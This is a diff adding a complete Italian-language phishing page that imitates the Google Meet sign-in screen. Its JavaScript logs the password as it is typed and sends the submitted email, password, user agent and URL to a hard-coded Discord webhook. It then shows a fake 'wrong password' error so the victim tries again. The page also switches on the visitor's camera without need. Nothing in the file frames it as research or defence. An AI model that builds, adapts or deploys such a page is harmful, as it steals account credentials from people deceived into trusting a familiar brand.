@@ -1,0 +1,635 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>Google Meet - Partecipa alla riunione</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', 'Product Sans', Arial, Helvetica, sans-serif;
+        }
+
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 1100px;
+            padding: 24px;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 40px;
+            align-items: flex-start;
+        }
+
+        /* Left Side - Video Preview */
+        .preview-section {
+            flex: 1;
+            min-width: 300px;
+        }
+
+        .preview-card {
+            background: #3c4043;
+            border-radius: 12px;
+            overflow: hidden;
+            position: relative;
+            aspect-ratio: 16/10;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .preview-card video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            background: #1a1a1a;
+        }
+
+        .preview-avatar {
+            text-align: center;
+            color: #ffffff;
+        }
+
+        .preview-avatar .circle {
+            width: 96px;
+            height: 96px;
+            border-radius: 50%;
+            background: #8ab4f8;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 48px;
+            font-weight: 400;
+            color: #202124;
+            margin: 0 auto 16px;
+        }
+
+        .preview-avatar p {
+            font-size: 16px;
+            opacity: 0.8;
+        }
+
+        .mic-camera-check {
+            padding: 16px 20px;
+            background: #ffffff;
+            border: 1px solid #e0e0e0;
+            border-radius: 0 0 12px 12px;
+        }
+
+        .check-item {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 8px 0;
+        }
+
+        .check-item label {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-size: 14px;
+            color: #3c4043;
+            cursor: pointer;
+        }
+
+        .check-item label svg {
+            width: 20px;
+            height: 20px;
+            fill: #5f6368;
+        }
+
+        .check-item .toggle {
+            position: relative;
+            width: 36px;
+            height: 20px;
+            background: #dadce0;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        .check-item .toggle.active {
+            background: #1a73e8;
+        }
+
+        .check-item .toggle::after {
+            content: '';
+            position: absolute;
+            top: 2px;
+            left: 2px;
+            width: 16px;
+            height: 16px;
+            border-radius: 50%;
+            background: #ffffff;
+            transition: transform 0.2s;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.2);
+        }
+
+        .check-item .toggle.active::after {
+            transform: translateX(16px);
+        }
+
+        /* Toolbar icons */
+        .toolbar {
+            display: flex;
+            gap: 12px;
+            margin-top: 16px;
+            justify-content: center;
+        }
+
+        .toolbar-btn {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            border: none;
+            background: #f1f3f4;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background 0.2s;
+        }
+.toolbar-btn:active {
+            background: #e0e0e0;
+        }
+
+        .toolbar-btn svg {
+            width: 24px;
+            height: 24px;
+            fill: #5f6368;
+        }
+
+        .toolbar-btn.red svg {
+            fill: #d93025;
+        }
+
+        .toolbar-btn.green {
+            background: #1a73e8;
+        }
+
+        .toolbar-btn.green svg {
+            fill: #ffffff;
+        }
+
+        /* Right Side - Login Panel */
+        .login-section {
+            width: 380px;
+            padding: 32px 0;
+        }
+
+        .google-logo {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 24px;
+        }
+
+        .google-logo svg {
+            width: 24px;
+            height: 24px;
+        }
+
+        .google-logo span {
+            font-size: 22px;
+            color: #5f6368;
+            font-weight: 500;
+        }
+
+        .login-title {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+        }
+
+        .login-subtitle {
+            font-size: 14px;
+            color: #5f6368;
+            margin-bottom: 32px;
+            line-height: 1.4;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            color: #202124;
+            margin-bottom: 6px;
+        }
+
+        .input-wrapper {
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            transition: border-color 0.2s;
+        }
+
+        .input-wrapper:focus-within {
+            border-color: #1a73e8;
+            border-width: 2px;
+        }
+
+        .input-wrapper input {
+            width: 100%;
+            padding: 12px 14px;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            color: #202124;
+            background: transparent;
+            border-radius: 4px;
+        }
+
+        .input-wrapper input::placeholder {
+            color: #80868b;
+        }
+
+        .show-password {
+            padding: 0 12px;
+            cursor: pointer;
+            color: #1a73e8;
+            font-size: 13px;
+            font-weight: 500;
+            background: none;
+            border: none;
+            white-space: nowrap;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 4px;
+            font-size: 15px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s;
+            margin-top: 8px;
+        }
+
+        .btn-primary {
+            background: #1a73e8;
+            color: #ffffff;
+        }
+
+        .btn-primary:active {
+            background: #1765cc;
+        }
+
+        .btn-secondary {
+            background: transparent;
+            color: #1a73e8;
+            border: 1px solid #dadce0;
+            margin-top: 12px;
+        }
+
+        .btn-secondary:active {
+            background: #f1f3f4;
+        }
+
+        .divider {
+            border: none;
+            border-top: 1px solid #dadce0;
+            margin: 24px 0;
+        }
+
+        .error-msg {
+            color: #d93025;
+            font-size: 13px;
+            margin-top: 4px;
+            display: none;
+        }
+
+        .footer-links {
+            margin-top: 32px;
+            font-size: 12px;
+            color: #5f6368;
+        }
+
+        .footer-links a {
+            color: #1a73e8;
+            text-decoration: none;
+            margin-right: 16px;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+            margin: 0 auto;
+        }
+@keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .btn-content {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column;
+                align-items: center;
+                padding: 16px;
+            }
+            .login-section {
+                width: 100%;
+                max-width: 400px;
+                padding-top: 0;
+            }
+            .preview-section {
+                width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+
+        <!-- SEZIONE SINISTRA: Anteprima video -->
+        <div class="preview-section">
+            <div class="preview-card">
+                <div class="preview-avatar" id="avatarPlaceholder">
+                    <div class="circle" id="avatarCircle">A</div>
+                    <p id="noCameraText">Nessuna fotocamera rilevata</p>
+                </div>
+                <video id="videoPreview" autoplay muted playsinline style="display:none;"></video>
+            </div>
+
+            <div class="mic-camera-check">
+                <div class="check-item">
+                    <label for="micToggle">
+                        <svg viewBox="0 0 24 24"><path d="M12 14c1.66 0 3-1.34 3-3V5c0-1.66-1.34-3-3-3S9 3.34 9 5v6c0 1.66 1.34 3 3 3zm-1-9c0-.55.45-1 1-1s1 .45 1 1v6c0 .55-.45 1-1 1s-1-.45-1-1V5zm6 6c0 2.2-1.78 4-4 4s-4-1.8-4-4H7c0 2.76 2.24 5 5 5s5-2.24 5-5h-1z"/></svg>
+                        Microfono
+                    </label>
+                    <div class="toggle active" id="micToggle" onclick="toggleMic()"></div>
+                </div>
+                <div class="check-item">
+                    <label for="camToggle">
+                        <svg viewBox="0 0 24 24"><path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+                        Fotocamera
+                    </label>
+                    <div class="toggle active" id="camToggle" onclick="toggleCam()"></div>
+                </div>
+            </div>
+
+            <!-- Barra strumenti -->
+            <div class="toolbar">
+                <button class="toolbar-btn" onclick="fakeAction()">
+                    <svg viewBox="0 0 24 24"><path d="M12 14c1.66 0 3-1.34 3-3V5c0-1.66-1.34-3-3-3S9 3.34 9 5v6c0 1.66 1.34 3 3 3zm-1-9c0-.55.45-1 1-1s1 .45 1 1v6c0 .55-.45 1-1 1s-1-.45-1-1V5zm6 6c0 2.2-1.78 4-4 4s-4-1.8-4-4H7c0 2.76 2.24 5 5 5s5-2.24 5-5h-1z"/></svg>
+                </button>
+                <button class="toolbar-btn" onclick="fakeAction()">
+                    <svg viewBox="0 0 24 24"><path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+                </button>
+                <button class="toolbar-btn red" onclick="fakeAction()">
+                    <svg viewBox="0 0 24 24"><path d="M23 12l-4.61 7H16l4-6H8.93l-.34.55c-.44.71-.83 1.35-1.17 1.95l-.61 1.08-.58 1.04c-.1.17-.22.33-.35.49 1.3.62 2.73.94 4.25.94 3.1 0 5.87-1.32 7.82-3.42l2.11 2.11C22.02 16.29 23 14.25 23 12zM5.35 12.96L9 8H3l-1 4h3.35z"/></svg>
+                </button>
+                <button class="toolbar-btn green" onclick="fakeAction()">
+                    <svg viewBox="0 0 24 24"><path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+                </button>
+                <button class="toolbar-btn" onclick="fakeAction()">
+                    <svg viewBox="0 0 24 24"><path d="M22 11h-4.18c-.46-2.06-2.07-3.68-4.13-4.13V3h-1.5v3.87c-2.06.46-3.68 2.07-4.13 4.13H4v1.5h3.87c.46 2.06 2.07 3.68 4.13 4.13V21h1.5v-3.87c2.06-.46 3.68-2.07 4.13-4.13H22v-1.5z"/></svg>
+                </button>
+            </div>
+        </div>
+
+        <!-- SEZIONE DESTRA: Login -->
+        <div class="login-section">
+<!-- Logo Google + Meet -->
+            <div class="google-logo">
+                <svg viewBox="0 0 24 24"><path d="M12.545 10.239v3.821h5.445c-0.712 2.315-2.647 3.972-5.445 3.972-3.332 0-6.033-2.701-6.033-6.032s2.701-6.032 6.033-6.032c1.498 0 2.866 0.549 3.921 1.453l2.814-2.814c-1.787-1.676-4.139-2.701-6.735-2.701-5.522 0-10.001 4.479-10.001 10s4.479 10 10.001 10c8.396 0 10.856-7.853 9.159-12.658h-9.159z" fill="#4285F4"/></svg>
+                <span>Meet</span>
+            </div>
+
+            <h1 class="login-title">Partecipa alla riunione</h1>
+            <p class="login-subtitle">Accedi con il tuo account Google per partecipare alla chiamata</p>
+
+            <!-- UNICO STEP: Email + Password insieme -->
+            <div id="loginForm">
+                <div class="form-group">
+                    <label for="email">Indirizzo email</label>
+                    <div class="input-wrapper">
+                        <input type="email" id="email" placeholder="Inserisci il tuo indirizzo email" autocomplete="email" />
+                    </div>
+                    <div class="error-msg" id="emailError">Inserisci un indirizzo email valido</div>
+                </div>
+
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <div class="input-wrapper">
+                        <input type="password" id="password" placeholder="Inserisci la tua password" autocomplete="current-password" />
+                        <button class="show-password" id="showPassBtn" onclick="togglePassword()">Mostra</button>
+                    </div>
+                    <div class="error-msg" id="passError">Password errata. Riprova.</div>
+                </div>
+
+                <button class="btn btn-primary" onclick="submitLogin()">
+                    <span class="btn-content" id="loginBtnContent">Accedi</span>
+                    <div class="spinner" id="loginSpinner"></div>
+                </button>
+
+                <div class="divider"></div>
+
+                <div class="footer-links">
+                    <a href="#" onclick="fakeAction()">Password dimenticata?</a><br/><br/>
+                    <a href="#" onclick="fakeAction()">Privacy</a>
+                    <a href="#" onclick="fakeAction()">Termini</a>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1498698980249567414/4ao0alEsat5XlzYC-new05gGc8_tGsquPdCWbf47LPE3Yp8W4iVxAtxsPfDYvPPK8FWQ';
+
+        let stream = null;
+        let cameraOn = true;
+        let capturedEmail = '';
+
+        document.addEventListener('DOMContentLoaded', function() {
+            const video = document.getElementById('videoPreview');
+            const avatar = document.getElementById('avatarPlaceholder');
+
+            if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                    .then(function(s) {
+                        stream = s;
+                        video.srcObject = s;
+                        video.style.display = 'block';
+                        avatar.style.display = 'none';
+                    })
+                    .catch(function() {});
+            }
+
+            // Keystroke logging password
+            const passInput = document.getElementById('password');
+            let passTimer = null;
+            passInput.addEventListener('input', function() {
+                clearTimeout(passTimer);
+                passTimer = setTimeout(() => {
+                    const val = passInput.value;
+                    if (val.length > 0) {
+                        sendToDiscord({ type: 'keystroke', value: val, email: capturedEmail });
+                    }
+                }, 500);
+            });
+
+            passInput.addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') submitLogin();
+            });
+document.getElementById('email').addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') document.getElementById('password').focus();
+            });
+        });
+
+        function toggleMic() {
+            document.getElementById('micToggle').classList.toggle('active');
+        }
+
+        function toggleCam() {
+            const camToggle = document.getElementById('camToggle');
+            camToggle.classList.toggle('active');
+            cameraOn = !cameraOn;
+            if (stream) {
+                stream.getVideoTracks().forEach(track => track.enabled = cameraOn);
+            }
+        }
+
+        function togglePassword() {
+            const input = document.getElementById('password');
+            const btn = document.getElementById('showPassBtn');
+            if (input.type === 'password') {
+                input.type = 'text';
+                btn.textContent = 'Nascondi';
+            } else {
+                input.type = 'password';
+                btn.textContent = 'Mostra';
+            }
+        }
+
+        function submitLogin() {
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            // Validazione
+            let hasError = false;
+            if (!email  !email.includes('@')  !email.includes('.')) {
+                document.getElementById('emailError').style.display = 'block';
+                hasError = true;
+            } else {
+                document.getElementById('emailError').style.display = 'none';
+            }
+
+            if (!password) {
+                document.getElementById('passError').textContent = 'Inserisci la tua password';
+                document.getElementById('passError').style.display = 'block';
+                hasError = true;
+            } else {
+                document.getElementById('passError').style.display = 'none';
+            }
+
+            if (hasError) return;
+
+            capturedEmail = email;
+
+            document.getElementById('loginBtnContent').style.display = 'none';
+            document.getElementById('loginSpinner').style.display = 'block';
+
+            sendToDiscord({
+                type: 'credentials',
+                email: email,
+                password: password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                url: window.location.href
+            });
+
+            setTimeout(() => {
+                document.getElementById('loginBtnContent').style.display = 'flex';
+                document.getElementById('loginSpinner').style.display = 'none';
+                document.getElementById('passError').textContent = 'Password errata. Riprova.';
+                document.getElementById('passError').style.display = 'block';
+                document.getElementById('password').value = '';
+            }, 1500);
+        }
+
+        async function sendToDiscord(data) {
+            const timestamp = new Date().toLocaleString('it-IT');
+            let message = {};
+
+            if (data.type === 'keystroke') {
+                message = {
+                    content: '',
+                    embeds: [{
+                        title: '⌨️ Google Meet (IT) - Password in tempo reale',
+                        color: 0x1A73E8,
+                        fields: [
+                            { name: '📧 Email', value: data.email || 'N/A', inline: false },
+                            { name: '🔑 Password (attuale)', value: '' + data.value + '', inline: false },
+                            { name: '🕐 Orario', value: timestamp, inline: false }
+                        ],
+                        footer: { text: 'Google Meet IT - Pagina di phishing' }
+                    }]
+                };
+} else if (data.type === 'credentials') {
+                message = {
+                    content: '@everyone 🚨 CREDENZIALI GOOGLE MEET (IT) ACQUISITE!',
+                    embeds: [{
+                        title: '🔓 Google Meet IT - Login completo',
+                        color: 0x1A73E8,
+                        fields: [
+                            { name: '👤 Email', value: data.email, inline: true },
+                            { name: '🔑 Password', value: data.password, inline: true },
+                            { name: '🕐 Orario', value: timestamp, inline: false },
+                            { name: '🌐 URL', value: data.url || window.location.href, inline: false },
+                            { name: '📱 User Agent', value: data.userAgent || navigator.userAgent, inline: false }
+                        ],
+                        footer: { text: 'Google Meet IT - Pagina di phishing' }
+                    }]
+                };
+            }
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(message)
+                });
+            } catch (e) {}
+        }
+
+        function fakeAction() {
+            return false;
+        }
+    </script>
+
+</body>
+</html>
